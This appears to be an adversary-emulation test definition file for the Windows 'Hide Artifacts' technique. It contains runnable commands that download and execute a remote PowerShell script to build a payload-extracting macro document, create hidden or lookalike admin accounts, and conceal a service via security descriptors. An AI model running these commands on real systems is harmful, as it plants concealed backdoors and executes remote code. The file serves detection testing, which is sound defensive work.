@@ -1,0 +1,95 @@
+technique_id: T1564
+name: Hide Artifacts
+platform: windows
+tests:
+- name: Extract binary files via VBA
+  description: "This module extracts a binary (calc.exe) from inside of another binary.\
+    \ \n\nIn the wild maldoc authors will use this technique to hide binaries inside\
+    \ of files stored \nwithin the office document itself. An example of this technique\
+    \ can be seen in sample\n\nf986040c7dd75b012e7dfd876acb33a158abf651033563ab068800f07f508226\n\
+    \nThis sample contains a document inside of itself. Document 1 is the actual maldoc\
+    \ itself, document 2\nis the same document without all the malicious code. Document\
+    \ 1 will copy Document 2 to the file system\nand then \"peek\" inside of this\
+    \ document and pull out the oleObject.bin file. Contained inside of this\noleObject.bin\
+    \ file is a payload that is parsed out and executed on the file system."
+  command: '$macro = [System.IO.File]::ReadAllText("PathToAtomicsFolder\T1564\src\T1564-macrocode.txt")
+
+    $macro = $macro -replace "aREPLACEMEa", "PathToAtomicsFolder\T1564\bin\extractme.bin"
+
+    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (iwr "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1"
+    -UseBasicParsing)
+
+    Invoke-Maldoc -macroCode "$macro" -officeProduct "Word" -sub "Extract" -NoWrap
+
+    '
+  cleanup: 'Remove-Item "$env:TEMP\extracted.exe" -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Create a Hidden User Called "$"
+  description: Creating a user with a username containing "$"
+  command: net user $ ATOMIC123! /add /active:yes
+  cleanup: net user $ /DELETE 2>&1
+  input_arguments: {}
+- name: Create an "Administrator " user (with a space on the end)
+  description: Creating a user with a username containing with a space on the end
+  command: New-LocalUser -Name "Administrator " -NoPassword
+  cleanup: Remove-LocalUser -Name "Administrator " 2>&1 | out-null
+  input_arguments: {}
+- name: Create and Hide a Service with sc.exe
+  description: 'The following technique utilizes sc.exe and sdset to change the security
+    descriptor of a service and "hide" it from Get-Service or sc query.
+
+
+    Upon successful execution, sc.exe creates a new service changes the security descriptor.
+
+
+    https://twitter.com/Alh4zr3d/status/1580925761996828672
+
+    https://learn.microsoft.com/en-us/windows/win32/secauthz/security-descriptor-string-format'
+  command: 'sc.exe create #{service_name} binPath= "#{executable_command}"
+
+    sc sdset #{service_name} "D:(D;;DCLCWPDTSD;;;IU)(D;;DCLCWPDTSD;;;SU)(D;;DCLCWPDTSD;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;CCLCSWLOCRRC;;;SU)(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)S:(AU;FA;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;WD)"
+
+    '
+  cleanup: 'sc sdset #{service_name} "D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;CCLCSWLOCRRC;;;SU)S:(AU;FA;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;WD)"
+
+    sc.exe delete #{service_name}
+
+    '
+  input_arguments:
+    service_name:
+      description: Name of service to create
+      type: string
+      default: AtomicService
+    executable_command:
+      description: Command to execute as a service
+      type: string
+      default: C:\Windows\System32\calc.exe
+- name: Command Execution with NirCmd
+  description: 'NirCmd is used by threat actors to execute commands, which can include
+    recon and privilege escalation via running commands via the SYSTEM account
+
+    See https://www.kroll.com/en/insights/publications/cyber/black-basta-technical-analysis'
+  command: 'cmd /c "#{nircmd_location}" #{command_to_execute}
+
+    '
+  cleanup: 'cmd /c "#{nircmd_location}" #{cleanup_command_to_execute} -erroraction
+    silentlycontinue | out-null
+
+    '
+  input_arguments:
+    nircmd_location:
+      description: Location of nircmd executable
+      type: Path
+      default: PathToAtomicsFolder\..\ExternalPayloads\nircmd.exe
+    command_to_execute:
+      description: Command for nircmd to execute
+      type: Path
+      default: win child class "Shell_TrayWnd" hide class "TrayClockWClass"
+    cleanup_command_to_execute:
+      description: Cleanup command to undo the arbitrary command ran by nircmd
+      type: Path
+      default: win child class "Shell_TrayWnd" show class "TrayClockWClass"
